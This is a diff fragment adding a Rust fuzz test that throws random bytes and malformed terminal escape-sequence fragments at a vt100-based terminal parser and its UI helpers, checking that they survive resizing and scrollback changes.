+            b"\x1b]0;\xf0\x9f\x98\x80\x07", b"\x1b]2;", b"\x1b[6n", b"\x1b[5n", b"\x1b[c", b"\x1b[>c", b"\x1b[?1049h", b"\x1b[?1049l", b"\x1b[H\x1b[2J\x1b[3J", b"\x1b[999;999H",
+            b"\x1b[65535;65535H", b"\x1b[0;0r", b"\x1b[5;2r", b"\x1b[99999999999999999999A", b"\x1b[;;;;;;;;m", b"\x1b[38;2;;;m", b"\x1b[38;5;999m", b"\x1b[?2004h", b"\x1b[K", b"\x1b[1@",
+            b"\x1b[999P", b"\x1b[999L", b"\x1b[999M", b"\x1bM", b"\x1bD", b"\x1bc", b"\x1b7\x1b8", b"\x1bP", b"\x1b\\", b"\r\n", b"\n\n\n\n", b"\t\t", b"\x08\x08\x08",
+            "日本語🙂".as_bytes(), b"\xe6\x97", b"\xc3", b"\xf0\x9f", "e\u{301}\u{302}".as_bytes(), b"C:\\x\\y.rs:3:4 ", b"https://a.b/c ", b"/mnt/c/x:1 ",
+        ];
+        for round in 0..120 {
+            let wsl = round % 3 == 0;
+            let cb = Cb { nonce: "k".into(), no_c: round % 5 == 0, wsl: wsl.then(String::new), ..Default::default() };
+            let mut p = vt100::Parser::new_with_callbacks(nz(1 + (rnd() % 12) as u16), nz(1 + (rnd() % 50) as u16), (rnd() % 40) as usize, cb);
+            for _ in 0..200 {
+                let mut buf = Vec::new();
+                for _ in 0..(1 + rnd() % 6) {
+                    match rnd() % 3 {
+                        0 => buf.extend((0..rnd() % 16).map(|_| rnd() as u8)),
+                        1 => buf.extend_from_slice(frags[(rnd() % frags.len() as u64) as usize]),
+                        _ => {
+                            let pool = b"abc \x1b[];0123456789;?\x07";
+                            buf.extend((0..rnd() % 12).map(|_| pool[(rnd() % pool.len() as u64) as usize]))
+                        }
+                    }
+                }
+                p.process(&buf);
+                if rnd() % 17 == 0 {
+                    resize_parser(&mut p, 1 + (rnd() % 14) as u16, 1 + (rnd() % 60) as u16);
+                }
+                if rnd() % 13 == 0 {
+                    let sb = (rnd() % 50) as usize;
+                    p.screen_mut().set_scrollback(sb);
+                }
+                // Everything the UI reads each frame.
+                let s = p.screen();
+                let cb = p.callbacks();
+                let _ = (cb.typed(s), cb.top(s), cb.abs_cursor(s), last_output_block(cb));
+                let (rows, cols) = s.size();
+                let r = (rnd() % rows.get() as u64) as u16;
+                let _ = row_cells(s, r);
+                let _ = link_at_cell(s, r, (rnd() % cols.get() as u64) as u16, Path::new(r"C:\devsuite-fuzz-none"), cb.wsl.as_deref());
+                let _ = p.callbacks_mut().replies.split_off(0);
+            }
+            let lines = all_lines(&mut p);
+            assert!(!lines.is_empty());
+        }
     }
 }
